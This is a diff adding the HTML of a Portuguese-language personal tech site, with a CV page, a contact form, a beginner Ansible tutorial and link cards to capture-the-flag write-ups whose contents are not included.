@@ -1,0 +1,2452 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+  <title>Meu Site Pessoal | Home</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <script src="https://unpkg.com/lucide@latest"></script>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+
+  <link rel="stylesheet" href="css/style.css">
+  <script src="js/script.js"></script>
+
+  <script src="https://cdn.tailwindcss.com?plugins=typography"></script>
+
+</head>
+
+<body class="bg-gray-50 text-gray-800 transition-colors duration-300">
+
+  <div class="flex h-screen">
+    <aside id="sidebar" class="fixed inset-y-0 left-0 bg-white border-r border-gray-200 w-64 p-6 transform -translate-x-full md:relative md:translate-x-0 transition-transform duration-300 ease-in-out z-30">
+      <div class="flex items-center gap-3 mb-8">
+        <div class="bg-indigo-500 p-2 rounded-lg">
+          <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#ffffff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M4.5 16.5c-1.5 1.26-2 5-2 5s3.74-.5 5-2c.71-.84.7-2.13-.09-2.91a2.18 2.18 0 0 0-2.91-.09z"></path>
+            <path d="m12 15-3-3a22 22 0 0 1 2-3.95A12.88 12.88 0 0 1 22 2c0 2.72-.78 7.5-6 11a22.35 22.35 0 0 1-4 2z"></path>
+            <path d="M9 12H4s.55-3.03 2-4c1.62-1.08 5 0 5 0"></path>
+            <path d="M12 15v5s3.03-.55 4-2c1.08-1.62 0-5 0-5"></path>
+          </svg>
+        </div>
+        <h1 class="text-xl font-bold text-gray-900">Felipe Lima</h1>
+      </div>
+
+      <nav class="flex flex-col space-y-2">
+        <a href="#home" class="nav-link flex items-center gap-3 px-3 py-2 rounded-md text-gray-600 hover:bg-gray-100 font-medium active">
+          <i data-lucide="home" class="w-5 h-5"></i>
+          Início
+        </a>
+        <a href="#docs" class="nav-link flex items-center gap-3 px-3 py-2 rounded-md text-gray-600 hover:bg-gray-100 font-medium">
+          <i data-lucide="book-marked" class="w-5 h-5"></i>
+          Documentações
+        </a>
+        <a href="#tutorials" class="nav-link flex items-center gap-3 px-3 py-2 rounded-md text-gray-600 hover:bg-gray-100 font-medium">
+          <i data-lucide="graduation-cap" class="w-5 h-5"></i>
+          Tutoriais
+        </a>
+        <a href="#tips" class="nav-link flex items-center gap-3 px-3 py-2 rounded-md text-gray-600 hover:bg-gray-100 font-medium">
+          <i data-lucide="lightbulb" class="w-5 h-5"></i>
+          Dicas
+        </a>
+        <a href="#writeups" class="nav-link flex items-center gap-3 px-3 py-2 rounded-md text-gray-600 hover:bg-gray-100 font-medium">
+          <i data-lucide="shield-check" class="w-5 h-5"></i>
+          Writeups
+        </a>
+        <a href="#about" class="nav-link flex items-center gap-3 px-3 py-2 rounded-md text-gray-600 hover:bg-gray-100 font-medium">
+          <i data-lucide="user-circle" class="w-5 h-5"></i>
+          Sobre Mim
+        </a>
+        <a href="#contact" class="nav-link flex items-center gap-3 px-3 py-2 rounded-md text-gray-600 hover:bg-gray-100 font-medium">
+          <i data-lucide="mail" class="w-5 h-5"></i>
+          Contato
+        </a>
+      </nav>
+
+      <div class="absolute bottom-4 left-4 right-4 text-xs text-center text-gray-400">
+        Feito com ❤️ para GitHub Pages.
+      </div>
+    </aside>
+
+    <div class="flex-1 flex flex-col overflow-hidden">
+      <header class="flex items-center justify-between p-4 border-b border-gray-200 bg-white/50 backdrop-blur-sm sticky top-0 z-20">
+        <button id="menu-button" class="md:hidden text-gray-600">
+          <i data-lucide="menu" class="w-6 h-6"></i>
+        </button>
+        <div class="relative w-full max-w-xs ml-4 md:ml-0">
+          <i data-lucide="search" class="absolute left-3 top-1/2 -translate-y-1/2 w-5 h-5 text-gray-400"></i>
+          <input type="text" id="search-input" placeholder="Buscar..." class="w-full bg-gray-100 border border-transparent rounded-md pl-10 pr-4 py-2 text-sm focus:outline-none focus:ring-2 focus:ring-indigo-500">
+          <div id="search-results" class="absolute left-0 right-0 top-full mt-1 bg-white border border-gray-200 rounded-md shadow-lg hidden z-50 max-h-96 overflow-y-auto"></div>
+        </div>
+        <div class="flex items-center gap-4">
+          <button id="favorites-toggle" class="text-gray-600 hover:text-yellow-500 transition-colors relative" title="Favoritos">
+            <i data-lucide="star" class="w-6 h-6"></i>
+            <span id="favorites-count" class="absolute -top-2 -right-2 bg-indigo-500 text-white text-xs rounded-full w-5 h-5 flex items-center justify-center hidden">0</span>
+          </button>
+          <a href="https://github.com/flfelipelima" target="_blank" class="text-gray-600 hover:text-indigo-500 transition-colors">
+            <i data-lucide="github" class="w-6 h-6"></i>
+          </a>
+        </div>
+      </header>
+
+      <main id="main-content" class="flex-1 overflow-y-auto p-0 md:p-0 relative">
+        <div class="reading-progress"></div>
+
+        <div class="flex items-center justify-center h-full">
+          <div class="text-center">
+            <i data-lucide="loader-2" class="w-12 h-12 animate-spin text-indigo-500"></i>
+            <p class="mt-4 text-gray-500">Carregando conteúdo...</p>
+          </div>
+        </div>
+      </main>
+    </div>
+  </div>
+
+  <div id="toast" class="toast">
+    <div class="flex items-center">
+      <i data-lucide="check-circle" class="w-5 h-5 mr-2 text-green-400"></i>
+      <span id="toast-message"></span>
+    </div>
+  </div>
+
+  <div id="favorites-sidebar" class="fixed inset-y-0 right-0 bg-white border-l border-gray-200 w-80 p-6 transform translate-x-full transition-transform duration-300 ease-in-out z-30 overflow-y-auto">
+    <div class="flex items-center justify-between mb-6">
+      <h2 class="text-xl font-bold text-gray-900">Favoritos</h2>
+      <button id="close-favorites" class="text-gray-500 hover:text-gray-700">
+        <i data-lucide="x" class="w-5 h-5"></i>
+      </button>
+    </div>
+    <div id="favorites-list" class="space-y-4">
+      <p class="text-gray-500 text-center py-8">Nenhum favorito adicionado ainda.</p>
+    </div>
+  </div>
+
+  <div id="page-templates" class="hidden">
+    <template id="page-home">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <div class="text-center mb-12">
+            <h1 class="text-4xl md:text-5xl font-bold text-gray-900 mb-4">Bem-vindo ao meu Espaço Digital</h1>
+            <p class="text-lg text-gray-600">Um lugar para compartilhar conhecimento, tutoriais e dicas sobre tecnologia e programação.</p>
+          </div>
+
+          <h2 class="text-2xl font-bold mb-6">Últimas Publicações</h2>
+          <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-6">
+            <a href="#docs-fog" class="nav-link block bg-white p-6 rounded-xl shadow-sm hover:shadow-lg transition-all transform hover:-translate-y-1 border border-gray-200">
+              <div class="flex items-center justify-center bg-blue-100 rounded-lg w-12 h-12 mb-4">
+                <i data-lucide="server" class="w-6 h-6 text-blue-600"></i>
+              </div>
+              <h3 class="font-semibold text-lg mb-2 text-gray-900">Fog Project em LAN</h3>
+              <p class="text-sm text-gray-500">Configurando um Servidor FOG Project</p>
+            </a>
+            <a href="#tips-tmux" class="nav-link block bg-white p-6 rounded-xl shadow-sm hover:shadow-lg transition-all transform hover:-translate-y-1 border border-gray-200">
+              <div class="flex items-center justify-center bg-blue-100 rounded-lg w-12 h-12 mb-4">
+                <i data-lucide="layout-grid" class="w-6 h-6 text-blue-600"></i>
+              </div>
+              <h3 class="font-semibold text-lg mb-2 text-gray-900">Gerenciando janelas com `tmux`</h3>
+              <p class="text-sm text-gray-500">Organize seu terminal e mantenha sessões ativas com `tmux`.</p>
+            </a>
+            <a href="#writeups-kenobi" class="nav-link block bg-white p-6 rounded-xl shadow-sm hover:shadow-lg transition-all transform hover:-translate-y-1 border border-gray-200">
+              <div class="flex items-center justify-center bg-teal-100 rounded-lg w-12 h-12 mb-4">
+                <i data-lucide="key-round" class="w-6 h-6 text-teal-600"></i>
+              </div>
+              <h3 class="font-semibold text-lg mb-2 text-gray-900">Writeup: Sala Kenobi</h3>
+              <p class="text-sm text-gray-500">Explorando vulnerabilidades em um servidor Linux com Samba e ProFTPD.</p>
+
+            </a>
+          </div>
+        </div>
+      </div>
+    </template>
+
+    <template id="page-docs">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <h1 class="text-3xl font-bold mb-6">Documentações</h1>
+          <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-6">
+            <a href="#docs-fog" class="nav-link block bg-white p-6 rounded-xl shadow-sm hover:shadow-lg transition-all transform hover:-translate-y-1 border border-gray-200">
+              <div class="flex items-center justify-center bg-blue-100 rounded-lg w-12 h-12 mb-4">
+                <i data-lucide="server" class="w-6 h-6 text-blue-600"></i>
+              </div>
+              <h3 class="font-semibold text-lg mb-2 text-gray-900">Fog Project em LAN</h3>
+              <p class="text-sm text-gray-500">Configurando um Servidor FOG Project</p>
+            </a>
+          </div>
+        </div>
+      </div>
+    </template>
+
+    <template id="page-tutorials">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <h1 class="text-3xl font-bold mb-6">Tutoriais</h1>
+          <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-6">
+            <a href="#tutorials-ansible" class="nav-link block bg-white p-6 rounded-xl shadow-sm hover:shadow-lg transition-all transform hover:-translate-y-1 border border-gray-200">
+              <div class="flex items-center justify-center bg-red-100 rounded-lg w-12 h-12 mb-4">
+                <i data-lucide="play-circle" class="w-6 h-6 text-red-600"></i>
+              </div>
+              <h3 class="font-semibold text-lg mb-2 text-gray-900">Iniciando com Ansible</h3>
+              <p class="text-sm text-gray-500">Aprenda os conceitos básicos de automação com Ansible.</p>
+            </a>
+          </div>
+        </div>
+      </div>
+    </template>
+
+    <template id="page-tips">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <h1 class="text-3xl font-bold mb-6">Dicas</h1>
+          <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-6">
+            <a href="#tips-tmux" class="nav-link block bg-white p-6 rounded-xl shadow-sm hover:shadow-lg transition-all transform hover:-translate-y-1 border border-gray-200">
+              <div class="flex items-center justify-center bg-blue-100 rounded-lg w-12 h-12 mb-4">
+                <i data-lucide="layout-grid" class="w-6 h-6 text-blue-600"></i>
+              </div>
+              <h3 class="font-semibold text-lg mb-2 text-gray-900">Gerenciando janelas com `tmux`</h3>
+              <p class="text-sm text-gray-500">Organize seu terminal e mantenha sessões ativas com `tmux`.</p>
+            </a>
+          </div>
+        </div>
+      </div>
+    </template>
+
+    <template id="page-writeups">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <h1 class="text-3xl font-bold mb-6">Writeups</h1>
+          <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-6">
+            <a href="#writeups-kenobi" class="nav-link block bg-white p-6 rounded-xl shadow-sm hover:shadow-lg transition-all transform hover:-translate-y-1 border border-gray-200">
+              <div class="flex items-center justify-center bg-teal-100 rounded-lg w-12 h-12 mb-4">
+                <i data-lucide="key-round" class="w-6 h-6 text-teal-600"></i>
+              </div>
+              <h3 class="font-semibold text-lg mb-2 text-gray-900">Writeup: Sala Kenobi</h3>
+              <p class="text-sm text-gray-500 mb-3">Explorando vulnerabilidades em um servidor Linux com Samba e ProFTPD.</p>
+              <span class="text-xs font-medium bg-green-100 text-green-800 px-2 py-1 rounded-full">Fácil</span>
+            </a>
+            <a href="#writeups-blue" class="nav-link block bg-white p-6 rounded-xl shadow-sm hover:shadow-lg transition-all transform hover:-translate-y-1 border border-gray-200">
+              <div class="flex items-center justify-center bg-blue-100 rounded-lg w-12 h-12 mb-4">
+                <i data-lucide="laptop" class="w-6 h-6 text-blue-600"></i>
+              </div>
+              <h3 class="font-semibold text-lg mb-2 text-gray-900">Writeup: Sala Blue</h3>
+              <p class="text-sm text-gray-500 mb-3">Explorando a vulnerabilidade EternalBlue em uma máquina Windows.</p>
+              <span class="text-xs font-medium bg-green-100 text-green-800 px-2 py-1 rounded-full">Fácil</span>
+            </a>
+            <a href="#writeups-lame" class="nav-link block bg-white p-6 rounded-xl shadow-sm hover:shadow-lg transition-all transform hover:-translate-y-1 border border-gray-200">
+              <div class="flex items-center justify-center bg-orange-100 rounded-lg w-12 h-12 mb-4">
+                <i data-lucide="server-off" class="w-6 h-6 text-orange-600"></i>
+              </div>
+              <h3 class="font-semibold text-lg mb-2 text-gray-900">Writeup: Sala Lame</h3>
+              <p class="text-sm text-gray-500 mb-3">Ganhando acesso root através de um backdoor no serviço VSFTPD.</p>
+              <span class="text-xs font-medium bg-yellow-100 text-yellow-800 px-2 py-1 rounded-full">Médio</span>
+            </a>
+          </div>
+        </div>
+      </div>
+    </template>
+    <template id="page-about">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <div class="text-center">
+            <img src="https://media.licdn.com/dms/image/v2/D4D03AQFdCjmhOVoOMA/profile-displayphoto-shrink_800_800/profile-displayphoto-shrink_800_800/0/1694832502626?e=1759968000&v=beta&t=4NzGocQ_Xs1IQ2nMgBGEWzdM7g2wowLN1Inkh6E_wTY" alt="Foto de Felipe Lima" class="w-32 h-32 rounded-full mx-auto mb-6 ring-4 ring-indigo-500/30">
+            <h1 class="text-4xl font-bold mb-2">Olá, eu sou Felipe Lima</h1>
+            <p class="text-xl text-indigo-500 font-medium">Cientista da Computação | Analista de TI | Entusiasta de Cibersegurança</p>
+          </div>
+          <div class="mt-10 prose max-w-2xl mx-auto">
+            <p>Sou um profissional apaixonado por resolver problemas e compartilhar conhecimento. Com experiência em suporte, infraestrutura, redes e segurança da informação, busco sempre aprender e me desenvolver na área de tecnologia.</p>
+
+            <h2>Experiência Profissional</h2>
+            <div class="bg-white rounded-lg p-6 shadow-sm mb-6">
+              <h3 class="text-lg font-semibold mb-2">Technical Support Specialist</h3>
+              <p class="text-gray-600 mb-2">Senac DF • 2024 - Presente</p>
+              <ul class="list-disc pl-5 text-gray-700">
+                <li>Suporte técnico e atendimento a usuários, prestando assistência em ambientes educacionais e corporativos.</li>
+                <li>Gestão de usuários no Active Directory, manutenção e controle de acessos.</li>
+                <li>Manutenção e configuração de sistemas operacionais Windows e Linux, assegurando a estabilidade dos ambientes computacionais.</li>
+                <li>Implementação de soluções tecnológicas para aprimorar a eficiência e a segurança do ambiente digital.</li>
+                <li>Aplicação de boas práticas de segurança da informação, contribuindo para a proteção dos sistemas e dados institucionais.</li>
+              </ul>
+            </div>
+
+
+            <h2>Habilidades Técnicas</h2>
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-4 mb-6">
+              <div class="bg-white rounded-lg p-4 shadow-sm">
+                <h3 class="font-semibold mb-2">Infraestrutura</h3>
+                <div class="flex flex-wrap gap-2">
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">Linux</span>
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">Docker</span>
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">VMware</span>
+
+                </div>
+              </div>
+              <div class="bg-white rounded-lg p-4 shadow-sm">
+                <h3 class="font-semibold mb-2">Redes</h3>
+                <div class="flex flex-wrap gap-2">
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">TCP/IP</span>
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">VPN</span>
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">Firewalls</span>
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">Switching</span>
+                </div>
+              </div>
+              <div class="bg-white rounded-lg p-4 shadow-sm">
+                <h3 class="font-semibold mb-2">Segurança</h3>
+                <div class="flex flex-wrap gap-2">
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">Pentest</span>
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">OWASP</span>
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">Kali Linux</span>
+                </div>
+              </div>
+              <div class="bg-white rounded-lg p-4 shadow-sm">
+                <h3 class="font-semibold mb-2">Desenvolvimento</h3>
+                <div class="flex flex-wrap gap-2">
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">Python</span>
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">Bash</span>
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">Git</span>
+                  <span class="bg-gray-100 px-3 py-1 rounded-full text-sm">HTML/CSS</span>
+                </div>
+              </div>
+            </div>
+
+            <h2>Certificados</h2>
+            <div class="certificates-container">
+              <ul class="certificates-list">
+                <li class="certificate-item">
+                  <div class="certificate-icon">
+                    <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                      <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
+                      <polyline points="22 4 12 14.01 9 11.01"></polyline>
+                    </svg>
+                  </div>
+                  <div class="certificate-info">
+                    <h3 class="certificate-title">CyberOps Associate</h3>
+                    <p class="certificate-institution">Cisco</p>
+                  </div>
+                </li>
+                <li class="certificate-item">
+                  <div class="certificate-icon">
+                    <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                      <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
+                      <polyline points="22 4 12 14.01 9 11.01"></polyline>
+                    </svg>
+                  </div>
+                  <div class="certificate-info">
+                    <h3 class="certificate-title">CCNA: Introdução às Redes</h3>
+                    <p class="certificate-institution">Cisco</p>
+                  </div>
+                </li>
+                <li class="certificate-item">
+                  <div class="certificate-icon">
+                    <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                      <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
+                      <polyline points="22 4 12 14.01 9 11.01"></polyline>
+                    </svg>
+                  </div>
+                  <div class="certificate-info">
+                    <h3 class="certificate-title">Cybersecurity</h3>
+                    <p class="certificate-institution">FIAP</p>
+                  </div>
+                </li>
+                <li class="certificate-item">
+                  <div class="certificate-icon">
+                    <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                      <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
+                      <polyline points="22 4 12 14.01 9 11.01"></polyline>
+                    </svg>
+                  </div>
+                  <div class="certificate-info">
+                    <h3 class="certificate-title">SOC Fundamentals</h3>
+                    <p class="certificate-institution">LetsDefend</p>
+                  </div>
+                </li>
+              </ul>
+            </div>
+          </div>
+        </div>
+      </div>
+    </template>
+    <template id="page-contact">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-2xl mx-auto">
+          <h1 class="text-3xl font-bold mb-6">Entre em Contato</h1>
+          <div class="grid grid-cols-1 md:grid-cols-2 gap-6 mb-10">
+            <div class="bg-white rounded-lg p-6 shadow-sm">
+              <div class="flex items-center mb-4">
+                <div class="bg-indigo-100 rounded-lg p-3 mr-4">
+                  <i data-lucide="mail" class="w-6 h-6 text-indigo-600"></i>
+                </div>
+                <div>
+                  <h3 class="font-semibold">Email</h3>
+                  <p class="text-gray-600">flfelipelima</p>
+                </div>
+              </div>
+            </div>
+            <div class="bg-white rounded-lg p-6 shadow-sm">
+              <div class="flex items-center mb-4">
+                <div class="bg-blue-100 rounded-lg p-3 mr-4">
+                  <i data-lucide="github" class="w-6 h-6 text-blue-600"></i>
+                </div>
+                <div>
+                  <h3 class="font-semibold">GitHub</h3>
+                  <p class="text-gray-600">@flfelipelima</p>
+                </div>
+              </div>
+            </div>
+            <div class="bg-white rounded-lg p-6 shadow-sm">
+              <div class="flex items-center mb-4">
+                <div class="bg-blue-500/10 rounded-lg p-3 mr-4">
+                  <i data-lucide="linkedin" class="w-6 h-6 text-blue-600"></i>
+                </div>
+                <div>
+                  <h3 class="font-semibold">LinkedIn</h3>
+                  <p class="text-gray-600">flfelipelima</p>
+                </div>
+              </div>
+            </div>
+            <div class="bg-white rounded-lg p-6 shadow-sm">
+              <div class="flex items-center mb-4">
+                <div class="bg-purple-100 rounded-lg p-3 mr-4">
+                  <i data-lucide="message-square" class="w-6 h-6 text-purple-600"></i>
+                </div>
+                <div>
+                  <h3 class="font-semibold">Discord</h3>
+                  <p class="text-gray-600">flfelipelima</p>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <div class="bg-white rounded-lg p-6 shadow-sm">
+            <h2 class="text-xl font-semibold mb-4">Envie uma mensagem</h2>
+            <form id="contact-form" class="space-y-4">
+              <div>
+                <label for="name" class="block text-sm font-medium text-gray-700 mb-1">Nome</label>
+                <input type="text" id="name" name="name" required class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900">
+              </div>
+              <div>
+                <label for="email" class="block text-sm font-medium text-gray-700 mb-1">Email</label>
+                <input type="email" id="email" name="email" required class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900">
+              </div>
+              <div>
+                <label for="message" class="block text-sm font-medium text-gray-700 mb-1">Mensagem</label>
+                <textarea id="message" name="message" rows="4" required class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900"></textarea>
+              </div>
+              <button type="submit" class="w-full bg-indigo-600 hover:bg-indigo-700 text-white font-medium py-2 px-4 rounded-md transition-colors flex items-center justify-center">
+                <i data-lucide="send" class="w-5 h-5 mr-2"></i>
+                Enviar Mensagem
+              </button>
+            </form>
+          </div>
+        </div>
+      </div>
+    </template>
+
+    <template id="page-tutorials-ansible">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <nav class="flex mb-6 text-sm text-gray-500">
+            <a href="#tutorials" class="nav-link hover:text-indigo-600">Tutoriais</a>
+            <span class="mx-2">/</span>
+            <span>Iniciando com Ansible</span>
+          </nav>
+
+          <article class="prose max-w-2xl mx-auto">
+            <header class="mb-8">
+              <h1 class="text-3xl md:text-4xl font-bold mb-4">Iniciando com Ansible: Automação para Iniciantes</h1>
+              <div class="flex items-center text-sm text-gray-500">
+                <span>Publicado em 15 de Maio, 2023</span>
+                <span class="mx-2">•</span>
+                <span>10 min de leitura</span>
+              </div>
+            </header>
+
+            <div class="article-actions flex justify-between items-center mb-8 py-4 border-t border-b border-gray-200">
+              <div class="flex items-center space-x-4">
+                <button id="reading-mode-toggle" class="flex items-center text-sm text-gray-500 hover:text-indigo-600">
+                  <i data-lucide="book-open" class="w-4 h-4 mr-1"></i>
+                  Modo leitura
+                </button>
+                <button id="favorite-article" class="favorite-btn flex items-center text-sm text-gray-500 hover:text-yellow-500" data-article-id="tutorials-ansible">
+                  <i data-lucide="star" class="w-4 h-4 mr-1"></i>
+                  Favoritar
+                </button>
+              </div>
+              <div class="flex items-center space-x-2">
+                <button class="social-share-btn text-gray-500 hover:text-blue-600" data-network="twitter">
+                  <i class="fab fa-twitter"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-blue-800" data-network="linkedin">
+                  <i class="fab fa-linkedin"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-gray-800" data-network="copy">
+                  <i data-lucide="link" class="w-4 h-4"></i>
+                </button>
+              </div>
+            </div>
+
+            <p>Ansible é uma ferramenta de automação incrivelmente poderosa que pode simplificar a gestão de configurações, deploy de aplicações e orquestração de tarefas em múltiplos servidores. Neste tutorial, vamos explorar os conceitos básicos do Ansible e como começar a usá-lo.</p>
+
+            <h2>O que é Ansible?</h2>
+            <p>Ansible é uma plataforma de automação de TI open-source que automatiza provisionamento, gestão de configuração, deploy de aplicações, orquestração intra-service, e muitas outras necessidades de TI.</p>
+
+            <p>Diferente de outras ferramentas, Ansible usa SSH para se comunicar com os nós gerenciados, não exigindo a instalação de agentes especiais nos servidores remotos.</p>
+
+            <h2>Instalação do Ansible</h2>
+            <p>Para instalar o Ansible em sistemas baseados em Debian/Ubuntu:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">sudo apt update
+sudo apt install ansible</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Para sistemas baseados em RHEL/CentOS:</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">sudo yum install epel-release
+sudo yum install ansible</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <h2>Configuração Básica</h2>
+            <p>O arquivo de configuração principal do Ansible está localizado em <code>/etc/ansible/ansible.cfg</code>. Você também pode criar um arquivo <code>ansible.cfg</code> no diretório atual do seu projeto.</p>
+
+            <p>O arquivo de inventário padrão está em <code>/etc/ansible/hosts</code>. Vamos criar um inventário simples:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-ini">[webservers]
+web1.example.com
+web2.example.com
+
+[databases]
+db1.example.com
+db2.example.com</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <h2>Primeiros Passos com Playbooks</h2>
+            <p>Playbooks são arquivos YAML que descrevem as tarefas a serem executadas. Vamos criar um playbook simples para instalar o Nginx:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-yaml">---
+- name: Install and start Nginx
+  hosts: webservers
+  become: yes
+
+  tasks:
+    - name: Install Nginx
+      apt:
+        name: nginx
+        state: latest
+
+    - name: Start Nginx service
+      service:
+        name: nginx
+        state: started
+        enabled: yes</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <h2>Executando o Playbook</h2>
+            <p>Para executar o playbook, use o comando:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">ansible-playbook -i inventory nginx-playbook.yml</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <h2>Módulos Úteis do Ansible</h2>
+            <p>O Ansible possui centenas de módulos para diferentes finalidades. Aqui estão alguns dos mais úteis:</p>
+
+            <table>
+              <thead>
+                <tr>
+                  <th>Módulo</th>
+                  <th>Descrição</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><code>apt</code></td>
+                  <td>Gerenciar pacotes em sistemas Debian/Ubuntu</td>
+                </tr>
+                <tr>
+                  <td><code>yum</code></td>
+                  <td>Gerenciar pacotes em sistemas RHEL/CentOS</td>
+                </tr>
+                <tr>
+                  <td><code>copy</code></td>
+                  <td>Copiar arquivos para os nós remotos</td>
+                </tr>
+                <tr>
+                  <td><code>template</code></td>
+                  <td>Template de arquivos usando Jinja2</td>
+                </tr>
+                <tr>
+                  <td><code>service</code></td>
+                  <td>Gerenciar serviços</td>
+                </tr>
+                <tr>
+                  <td><code>user</code></td>
+                  <td>Gerenciar usuários</td>
+                </tr>
+              </tbody>
+            </table>
+
+            <h2>Próximos Passos</h2>
+            <p>Agora que você conhece o básico do Ansible, aqui estão alguns tópicos para explorar em seguida:</p>
+
+            <ul>
+              <li>Variáveis e Facts do Ansible</li>
+              <li>Roles para organizar playbooks complexos</li>
+              <li>Usando tags para executar partes específicas dos playbooks</li>
+              <li>Handlers para executar tarefas apenas quando necessário</li>
+              <li>Templates Jinja2 para configurações dinâmicas</li>
+            </ul>
+
+            <div class="bg-blue-50 p-4 rounded-lg my-6">
+              <div class="flex">
+                <div class="flex-shrink-0">
+                  <i data-lucide="info" class="w-5 h-5 text-blue-400"></i>
+                </div>
+                <div class="ml-3">
+                  <h3 class="text-sm font-medium text-blue-800">Dica</h3>
+                  <div class="mt-2 text-sm text-blue-700">
+                    <p>Use o modo verbose (<code>-v</code>, <code>-vv</code>, ou <code>-vvv</code>) com o ansible-playbook para obter mais detalhes sobre a execução das tarefas.</p>
+                  </div>
+                </div>
+              </div>
+            </div>
+
+            <h2>Conclusão</h2>
+            <p>Ansible é uma ferramenta poderosa que pode simplificar significativamente a administração de sistemas. Com sua sintaxe simples e abordagem sem agentes, é uma excelente escolha para começar com automação de infraestrutura.</p>
+
+            <div class="mt-8 pt-6 border-t border-gray-200">
+              <h3 class="text-lg font-semibold mb-4">Comentários</h3>
+              <div id="comments-section" class="space-y-4">
+                <div class="bg-gray-50 p-4 rounded-lg">
+                  <p class="text-gray-500 text-sm">Nenhum comentário ainda. Seja o primeiro a comentar!</p>
+                </div>
+              </div>
+
+              <form id="comment-form" class="mt-6">
+                <div class="mb-4">
+                  <label for="comment-name" class="block text-sm font-medium text-gray-700 mb-1">Nome</label>
+                  <input type="text" id="comment-name" class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900">
+                </div>
+                <div class="mb-4">
+                  <label for="comment-text" class="block text-sm font-medium text-gray-700 mb-1">Comentário</label>
+                  <textarea id="comment-text" rows="3" class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900"></textarea>
+                </div>
+                <button type="submit" class="bg-indigo-600 hover:bg-indigo-700 text-white font-medium py-2 px-4 rounded-md transition-colors">
+                  Enviar Comentário
+                </button>
+              </form>
+            </div>
+          </article>
+        </div>
+      </div>
+    </template>
+
+    <template id="page-docs-fog">
+      <div class="page-content p-6 md:p-10">
